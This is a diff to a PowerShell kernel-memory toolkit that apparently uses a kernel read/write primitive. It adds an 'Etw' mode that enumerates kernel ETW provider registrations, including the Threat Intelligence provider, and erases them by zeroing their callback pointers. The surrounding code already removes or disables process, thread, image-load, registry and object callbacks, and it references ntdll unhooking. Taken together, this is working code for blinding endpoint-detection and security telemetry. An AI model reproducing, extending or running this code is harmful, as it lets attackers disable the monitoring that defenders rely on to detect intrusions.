@@ -2703,12 +2703,13 @@ function Invoke-VARead {
         [int]$BlockSize = 8,
         [switch]$AsLong,
         [switch]$AsInt,
+        [switch]$AsShort,
         [switch]$AsByte
     )
     Assert-KernelHandle $Handle
     if ($VA -ge 0L) { return $null }
 
-    $readSize = if ($AsLong -or $AsInt -or $AsByte) { [Math]::Max($BlockSize, 8) } else { $BlockSize }
+    $readSize = if ($AsLong -or $AsInt -or $AsShort -or $AsByte) { [Math]::Max($BlockSize, 8) } else { $BlockSize }
     if ($readSize -le 0) { return $null }
 
     $res = Read-KernelVaToUserAlloc -Handle $Handle -TargetVA $VA -Size $readSize
@@ -2722,6 +2723,9 @@ function Invoke-VARead {
         }
         if ($AsInt) {
             return [Int32][Marshal]::ReadInt32($res.AllocatedUserPtr, 0)
+        }
+        if ($AsShort) {
+            return [Int16][Marshal]::ReadInt16($res.AllocatedUserPtr, 0)
         }
         if ($AsByte) {
             return [byte][Marshal]::ReadByte($res.AllocatedUserPtr, 0)
@@ -7612,7 +7616,7 @@ function Enum-Callback {
         Enum-Callback -Type <type>                       -> list registered callbacks
         Enum-Callback -Type <type> -Erase -Slot <id>     -> erase/disable a specific callback
     .PARAMETER Type
-        Process, Thread, ImageLoad, Registry, ObProcess, ObThread
+        Process, Thread, ImageLoad, Registry, ObProcess, ObThread, Etw
     .PARAMETER Erase
         Switch to enable removal mode.
     .PARAMETER Slot
@@ -7626,7 +7630,7 @@ function Enum-Callback {
 
         [Parameter(Mandatory)][IntPtr]$Handle,
         [Parameter(Mandatory)]
-        [ValidateSet('Process','Thread','ImageLoad','Registry','ObProcess','ObThread')]
+        [ValidateSet('Process','Thread','ImageLoad','Registry','ObProcess','ObThread','Etw')]
         [string]$Type,
 
         [switch]$Erase,
@@ -7645,6 +7649,20 @@ function Enum-Callback {
 
     # --- Build module list for VA->module resolution ---
     $moduleList = Get-KernelModuleList -Handle $Handle
+
+    # --- Helper: resolve VA to module!symbol+disp ---
+    function Resolve-CallbackName {
+        param([Int64]$VA)
+        if ($VA -eq 0 -or $VA -gt 0) { return "-" }
+        $mod = Resolve-VaToModule -VA $VA -Modules $moduleList
+        $cbRva = $VA - $ntBase
+        if ($cbRva -gt 0 -and $cbRva -lt $ntInfo.ImageSize) {
+            $sym = Resolve-SymbolName -Rva $cbRva
+            if ($sym -and $sym.Displacement -eq 0) { return "$mod!$($sym.Name)" }
+            elseif ($sym) { return "$mod!$($sym.Name)+0x$("{0:X}" -f $sym.Displacement)" }
+        }
+        return $mod
+    }
 
     # --- Determine which symbols/exports we need ---
     $pdbSymbolMap = @{
@@ -7700,7 +7718,7 @@ function Enum-Callback {
 
                 $funcAddr = Get-Int64FromBytes -Bytes $blockBytes -Offset 0x08
                 $context  = Get-Int64FromBytes -Bytes $blockBytes -Offset 0x10
-                $modName  = Resolve-VaToModule -VA $funcAddr -Modules $moduleList
+                $modName  = Resolve-CallbackName -VA $funcAddr
 
                 $results += [PSCustomObject]@{
                     Slot     = $i
@@ -7720,7 +7738,6 @@ function Enum-Callback {
                 return
             }
 
-            # Read the slot to get the callback function address
             $arrayBytes = Read-KernelSafe -Handle $Handle -VA $arrayVA -Size 512
             if ($null -eq $arrayBytes) { Write-Error "Failed to read array."; return }
 
@@ -7736,9 +7753,8 @@ function Enum-Callback {
 
             $funcAddr = Get-Int64FromBytes -Bytes $blockBytes -Offset 0x08
 
-            # Resolve the removal API export
             $removeApiMap = @{
-                'Process'   = @{ Api = 'PsSetCreateProcessNotifyRoutine';  Args = @($funcAddr, [Int64]1) }  # (func, Remove=TRUE)
+                'Process'   = @{ Api = 'PsSetCreateProcessNotifyRoutine';  Args = @($funcAddr, [Int64]1) }
                 'Thread'    = @{ Api = 'PsRemoveCreateThreadNotifyRoutine'; Args = @($funcAddr) }
                 'ImageLoad' = @{ Api = 'PsRemoveLoadImageNotifyRoutine';    Args = @($funcAddr) }
             }
@@ -7751,7 +7767,7 @@ function Enum-Callback {
             }
 
             $apiVA = $ntBase + $apiExport.RVA
-            $modName = Resolve-VaToModule -VA $funcAddr -Modules $moduleList
+            $modName = Resolve-CallbackName -VA $funcAddr
 
             Write-Host "[*] Calling $($apiInfo.Api) to remove slot $Slot ($modName @ 0x$("{0:X}" -f $funcAddr))..." -ForegroundColor Yellow
             $callResult = Invoke-KernelFunctionAtVa -Handle $Handle -FunctionVA $apiVA -Args $apiInfo.Args
@@ -7761,7 +7777,6 @@ function Enum-Callback {
             } elseif ($Force.IsPresent) {
                 Write-Warning "$($apiInfo.Api) returned NTSTATUS=0x$("{0:X}" -f $callResult.ReturnValue) - -Force specified, nullifying slot $Slot."
 
-                # --- FORCE: nullify the 8-byte slot pointer in the callback array ---
                 $slotVA    = $arrayVA + ($Slot * 8)
                 $zeroBytes = [byte[]]::new(8)
                 Write-KernelVaMemory -Handle $Handle -TargetVA $slotVA -Bytes $zeroBytes
@@ -7794,7 +7809,6 @@ function Enum-Callback {
         $flink = Get-Int64FromBytes -Bytes $headBytes -Offset 0
 
         if (-not $Erase) {
-
             # --- ENUMERATE ---
             $results = @()
             $current = $flink
@@ -7807,13 +7821,13 @@ function Enum-Callback {
                 $nextFlink = Get-Int64FromBytes -Bytes $entryBytes -Offset 0x00
                 $cookie    = Get-Int64FromBytes -Bytes $entryBytes -Offset 0x18
                 $funcAddr  = Get-Int64FromBytes -Bytes $entryBytes -Offset 0x28
-                $modName   = Resolve-VaToModule -VA $funcAddr -Modules $moduleList
+                $modName   = Resolve-CallbackName -VA $funcAddr
 
                 $results += [PSCustomObject]@{
-                    Slot     = $idx
-                    Function = "0x{0:X}" -f $funcAddr
-                    Module   = $modName
-                    Cookie   = "0x{0:X}" -f $cookie
+                    Slot      = $idx
+                    Function  = "0x{0:X}" -f $funcAddr
+                    Module    = $modName
+                    Cookie    = "0x{0:X}" -f $cookie
                     EntryAddr = "0x{0:X}" -f $current
                 }
 
@@ -7824,7 +7838,6 @@ function Enum-Callback {
             return $results
 
         } else {
-
             # --- ERASE via CmUnRegisterCallback(Cookie) ---
             $current = $flink
             $idx     = 0
@@ -7836,9 +7849,8 @@ function Enum-Callback {
                 if ($idx -eq $Slot) {
                     $cookie   = Get-Int64FromBytes -Bytes $entryBytes -Offset 0x18
                     $funcAddr = Get-Int64FromBytes -Bytes $entryBytes -Offset 0x28
-                    $modName  = Resolve-VaToModule -VA $funcAddr -Modules $moduleList
+                    $modName  = Resolve-CallbackName -VA $funcAddr
 
-                    # Resolve CmUnRegisterCallback export
                     $apiExport = Resolve-ExportAddress -DllName "ntoskrnl.exe" -FunctionName "CmUnRegisterCallback"
                     if ($null -eq $apiExport) {
                         Write-Error "Export CmUnRegisterCallback not found."
@@ -7872,7 +7884,6 @@ function Enum-Callback {
     elseif ($isObType) {
         $exportName = if ($Type -eq 'ObProcess') { 'PsProcessType' } else { 'PsThreadType' }
 
-        # Resolve-ExportAddress: -DllName, -FunctionName -> .RVA
         $exportResult = Resolve-ExportAddress -DllName "ntoskrnl.exe" -FunctionName $exportName
         if ($null -eq $exportResult) {
             Write-Error "Export $exportName not found."
@@ -7881,14 +7892,12 @@ function Enum-Callback {
 
         $ptrVA = $ntBase + $exportResult.RVA
 
-        # Double deref: POBJECT_TYPE*
         $objTypeVA = Read-KernelInt64Safe -Handle $Handle -VA $ptrVA
         if ($objTypeVA -eq 0) {
             Write-Error "Failed to deref $exportName."
             return
         }
 
-        # Probe for CallbackList offset
         $cbListVA = 0
         $cbListOffset = 0
         foreach ($off in @(0xC8, 0xC0, 0xD0, 0xD8)) {
@@ -7900,7 +7909,6 @@ function Enum-Callback {
             $b = Get-Int64FromBytes -Bytes $probeBytes -Offset 8
 
             if ($f -eq $probeVA) {
-                # Empty self-ref list
                 $cbListVA = $probeVA
                 $cbListOffset = $off
                 break
@@ -7935,17 +7943,17 @@ function Enum-Callback {
                 $preOp     = Get-Int64FromBytes -Bytes $entryBytes -Offset 0x28
                 $postOp    = Get-Int64FromBytes -Bytes $entryBytes -Offset 0x30
 
-                $preMod  = if ($preOp -ne 0) { Resolve-VaToModule -VA $preOp -Modules $moduleList } else { "-" }
-                $postMod = if ($postOp -ne 0) { Resolve-VaToModule -VA $postOp -Modules $moduleList } else { "-" }
+                $preMod  = Resolve-CallbackName -VA $preOp
+                $postMod = Resolve-CallbackName -VA $postOp
 
                 $results += [PSCustomObject]@{
-                    Slot      = $idx
-                    PreOp     = "0x{0:X}" -f $preOp
-                    PreModule = $preMod
-                    PostOp    = "0x{0:X}" -f $postOp
+                    Slot       = $idx
+                    PreOp      = "0x{0:X}" -f $preOp
+                    PreModule  = $preMod
+                    PostOp     = "0x{0:X}" -f $postOp
                     PostModule = $postMod
-                    Enabled   = $enabled
-                    EntryAddr = "0x{0:X}" -f $current
+                    Enabled    = $enabled
+                    EntryAddr  = "0x{0:X}" -f $current
                 }
 
                 $current = $nextFlink
@@ -7953,8 +7961,7 @@ function Enum-Callback {
             }
 
             return $results
-        }
-        else {
+        } else {
             # --- ERASE: set Enabled field to 0 (safe disable without unlink) ---
             $current = $flink
             $idx     = 0
@@ -7964,7 +7971,6 @@ function Enum-Callback {
                 if ($null -eq $entryBytes) { break }
 
                 if ($idx -eq $Slot) {
-                    # OB_CALLBACK_ENTRY +0x14 = Enabled (ULONG, 4 bytes)
                     $enabledVA = $current + 0x14
                     $zeroBytes = [byte[]]::new(4)
                     Write-KernelVaMemory -Handle $Handle -TargetVA $enabledVA -Bytes $zeroBytes
@@ -7977,6 +7983,132 @@ function Enum-Callback {
             }
 
             Write-Warning "Slot $Slot not found (only $idx entries in list)."
+        }
+    }
+
+    # ======================================================================
+    # ETW PROVIDER CALLBACKS (all kernel ETW provider reg handles)
+    # ======================================================================
+    elseif ($Type -eq 'Etw') {
+        $provHandleNames = @(
+            'EtwThreatIntProvRegHandle',
+            'EtwKernelProvRegHandle',
+            'EtwApiCallsProvRegHandle',
+            'EtwCVEAuditProvRegHandle',
+            'EtwLpacProvRegHandle',
+            'EtwpEventTracingProvRegHandle',
+            'EtwpMemoryProvRegHandle',
+            'EtwAdminlessProvRegHandle',
+            'EtwSecurityMitigationsRegHandle',
+            'EtwAppCompatProvRegHandle',
+            'EtwpDiskProvRegHandle',
+            'EtwpFileProvRegHandle',
+            'EtwpNetProvRegHandle',
+            'EtwpPsProvRegHandle',
+            'IopLiveDumpEtwRegHandle'
+        )
+
+        # Resolve all handles and collect valid reg entries
+        $providers = @()
+        $globalSlot = 0
+
+        foreach ($symName in $provHandleNames) {
+            $rva = Resolve-SymbolRva -FunctionName $symName
+            if ($null -eq $rva -or $rva -le 0) { continue }
+
+            $handleVA   = $ntBase + $rva
+            $regEntryVA = Invoke-VARead -Handle $Handle -VA $handleVA -BlockSize 8 -AsLong
+            if ($regEntryVA -eq 0 -or $regEntryVA -gt 0) { continue }
+
+            # Read GuidEntry +0x20
+            $guidEntryVA = Invoke-VARead -Handle $Handle -VA ($regEntryVA + 0x20) -BlockSize 8 -AsLong
+            $guidStr = "-"
+            if ($guidEntryVA -ne 0 -and $guidEntryVA -lt 0) {
+                $gLow  = Invoke-VARead -Handle $Handle -VA ($guidEntryVA + 0x28) -BlockSize 8 -AsLong
+                $gHigh = Invoke-VARead -Handle $Handle -VA ($guidEntryVA + 0x30) -BlockSize 8 -AsLong
+                $gBytes = [BitConverter]::GetBytes($gLow) + [BitConverter]::GetBytes($gHigh)
+                $guidStr = ([Guid]::new([byte[]]$gBytes)).ToString()
+            }
+
+            # Walk RegListHead at GuidEntry +0x38
+            $regListHeadVA = $guidEntryVA + 0x38
+            $flink = Invoke-VARead -Handle $Handle -VA $regListHeadVA -BlockSize 8 -AsLong
+            $current = $flink
+            $localIdx = 0
+
+            while ($current -ne $regListHeadVA -and $current -ne 0 -and $localIdx -lt 64) {
+                $entryVA = $current
+
+                $providers += [PSCustomObject]@{
+                    GlobalSlot    = $globalSlot
+                    SymbolName    = $symName
+                    GUID          = $guidStr
+                    EntryVA       = $entryVA
+                    RegListHeadVA = $regListHeadVA
+                }
+
+                $current = Invoke-VARead -Handle $Handle -VA $entryVA -BlockSize 8 -AsLong
+                $localIdx++
+                $globalSlot++
+            }
+        }
+
+        if ($providers.Count -eq 0) {
+            Write-Warning "No ETW provider registrations found."
+            return
+        }
+
+        if (-not $Erase) {
+            # --- ENUMERATE ---
+            $results = @()
+
+            foreach ($prov in $providers) {
+                $entryVA = $prov.EntryVA
+
+                $callback    = Invoke-VARead -Handle $Handle -VA ($entryVA + 0x58) -BlockSize 8 -AsLong
+                $cbContext   = Invoke-VARead -Handle $Handle -VA ($entryVA + 0x50) -BlockSize 8 -AsLong
+                $flags       = Invoke-VARead -Handle $Handle -VA ($entryVA + 0x62) -BlockSize 2 -AsShort
+                $enableMask  = Invoke-VARead -Handle $Handle -VA ($entryVA + 0x64) -BlockSize 4 -AsInt
+
+                $modName = Resolve-CallbackName -VA $callback
+
+                $results += [PSCustomObject]@{
+                    Slot            = $prov.GlobalSlot
+                    Provider        = $prov.SymbolName -replace '(Etw|ProvRegHandle|RegHandle)',''
+                    GUID            = $prov.GUID
+                    Callback        = "0x{0:X}" -f $callback
+                    Module          = $modName
+                    CallbackContext = "0x{0:X}" -f $cbContext
+                    Flags           = "0x{0:X4}" -f $flags
+                    EnableMask      = "0x{0:X8}" -f $enableMask
+                    EntryAddr       = "0x{0:X}" -f $entryVA
+                }
+            }
+
+            return $results
+        }
+        else {
+            # --- ERASE: zero the Callback pointer at +0x58 for target slot ---
+            if ($Slot -lt 0 -or $Slot -ge $providers.Count) {
+                Write-Error "Slot must be 0-$($providers.Count - 1)."
+                return
+            }
+
+            $target  = $providers[$Slot]
+            $entryVA = $target.EntryVA
+
+            $callback = Invoke-VARead -Handle $Handle -VA ($entryVA + 0x58) -BlockSize 8 -AsLong
+            if ($callback -eq 0) {
+                Write-Warning "Slot $Slot ($($target.SymbolName)) Callback is already NULL."
+                return
+            }
+
+            $modName = Resolve-CallbackName -VA $callback
+
+            $callbackVA = $entryVA + 0x58
+            $zeroBytes  = [byte[]]::new(8)
+            Write-KernelVaMemory -Handle $Handle -TargetVA $callbackVA -Bytes $zeroBytes
+            Write-Host "[+] ETW slot $Slot ($($target.SymbolName)) erased — was $modName @ 0x$("{0:X}" -f $callback)" -ForegroundColor Green
         }
     }
 }
@@ -10095,7 +10227,7 @@ try {
     #>
 
     # Unhook Ntdll calls
-    #Invoke-UnhookProcess -Handle $hFile -ProcessId $PID
+    # Invoke-UnhookProcess -Handle $hFile -ProcessId $PID
 
     # Read process / VA / PA / page-table walk
     # $pt = Resolve-PageTableWalk -Handle $hFile -VA64 ([Int64]$TargetVA) -ProcessID $PID
